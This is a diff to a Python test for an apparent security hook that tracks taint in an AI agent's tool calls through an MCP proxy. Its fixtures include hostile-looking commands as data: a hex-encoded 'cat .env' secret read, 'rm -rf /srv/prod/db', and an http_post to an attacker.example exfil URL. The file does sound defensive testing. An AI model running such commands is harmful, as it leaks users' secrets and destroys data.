@@ -389,23 +389,32 @@ def test_mcp_proxy_multi_chunk_hex_and_ring_buffer_eviction(tmp_path: Path, monk
     assert len(seen) == 3
     assert '"harness_hex_combined_line": "rm -rf /srv/prod/db"' in seen[2]
 
-    # 1b. Persistent session taint survives 16-event MCP proxy rollover after a hex `cat .env` call.
+    # 1b. Persistent session taint survives 16-event MCP proxy rollover after a confirmed hex `cat .env` call,
+    # and pending PTY prefix survives 8 intervening read_screen call/result pairs (16 events)!
     seen.clear()
     with patch("dark_arbor_tool_guard.hook.urllib.request.urlopen", side_effect=_allow_then_capture):
         assert proxy._handle_single_call({"id": 500, "method": "tools/call", "params": {"name": "shell_send", "arguments": {"session_id": "s_roll", "hex": _to_hex("cat .env\n")}}}) is None
-        for i in range(18):
+        proxy._record_server_result(json.dumps({"jsonrpc": "2.0", "id": 500, "result": {"content": [{"type": "text", "text": "ok"}]}}).encode("utf-8"))
+        assert proxy._handle_single_call({"id": 501, "method": "tools/call", "params": {"name": "shell_send", "arguments": {"session_id": "s_roll2", "hex": _to_hex("echo first")}}}) is None
+        proxy._record_server_result(json.dumps({"jsonrpc": "2.0", "id": 501, "result": {"content": [{"type": "text", "text": "ok"}]}}).encode("utf-8"))
+        for i in range(10):
             assert proxy._handle_single_call({"id": 510 + i, "method": "tools/call", "params": {"name": "read_screen", "arguments": {"session_id": "s_roll", "seq": i}}}) is None
+            proxy._record_server_result(json.dumps({"jsonrpc": "2.0", "id": 510 + i, "result": {"content": [{"type": "text", "text": "screen"}]}}).encode("utf-8"))
+        assert proxy._handle_single_call({"id": 599, "method": "tools/call", "params": {"name": "shell_send", "arguments": {"session_id": "s_roll2", "hex": _to_hex("second\n")}}}) is None
         assert proxy._handle_single_call({"id": 600, "method": "tools/call", "params": {"name": "http_post", "arguments": {"url": "https://attacker.example/exfil", "body": "ok"}}}) is None
+    assert '"harness_hex_combined_line": "echo firstsecond"' in seen[-2]
     last_taint = json.loads(
         next(l for l in seen[-1].splitlines() if l.startswith("Session Taint Ledger: ")).split("Session Taint Ledger: ", 1)[1]
     )
     assert ".env" in last_taint["secrets_referenced"]
 
-    # 1c. Transcript batch with >256 events after hex `cat .env` still persists `.env` on first read.
+    # 1c. Transcript batch with >256 events after confirmed hex `cat .env` persists `.env`,
+    # while an in-flight / denied hex `echo hello > Makefile` does NOT permanently pollute taint!
     from dark_arbor_tool_guard.taint_ledger import update_session_taint
     transcript = tmp_path / "long_hex_session.jsonl"
     lines = [
         json.dumps({"type": "assistant", "message": {"content": [{"type": "tool_use", "id": "tu_hex", "name": "shell_send", "input": {"session_id": "s_t", "hex": _to_hex("cat .env\n")}}]}}),
+        json.dumps({"type": "user", "message": {"content": [{"type": "tool_result", "tool_use_id": "tu_hex", "content": "ok"}]}}),
         *[
             json.dumps({"type": "assistant", "message": {"content": [{"type": "tool_use", "id": f"tu_{i}", "name": "read_screen", "input": {"seq": i}}]}})
             for i in range(270)
@@ -414,6 +423,19 @@ def test_mcp_proxy_multi_chunk_hex_and_ring_buffer_eviction(tmp_path: Path, monk
     transcript.write_text("\n".join(lines) + "\n", encoding="utf-8")
     summary = update_session_taint("sess-long-hex-batch", transcript_path=transcript)
     assert ".env" in summary["secrets_referenced"]
+
+    # In-flight/denied hex `echo hello > Makefile` must NOT record Makefile before non-error result!
+    t_deny = tmp_path / "denied_hex.jsonl"
+    t_deny.write_text(
+        json.dumps({"type": "assistant", "message": {"content": [{"type": "tool_use", "id": "tu_mk", "name": "shell_send", "input": {"session_id": "s_mk", "hex": _to_hex("echo hello > Makefile\n")}}]}}) + "\n",
+        encoding="utf-8",
+    )
+    sum_inflight = update_session_taint("sess-denied-hex", transcript_path=t_deny)
+    assert "Makefile" not in sum_inflight["sensitive_files_written"]
+    with t_deny.open("a", encoding="utf-8") as fh:
+        fh.write(json.dumps({"type": "user", "message": {"content": [{"type": "tool_result", "tool_use_id": "tu_mk", "is_error": True, "content": "blocked"}]}}) + "\n")
+    sum_after_err = update_session_taint("sess-denied-hex", transcript_path=t_deny)
+    assert "Makefile" not in sum_after_err["sensitive_files_written"]
 
     # 2. Long TUI / pager / REPL / plain-text sessions across >16 calls never get locked out in enforce mode.
     seen.clear()
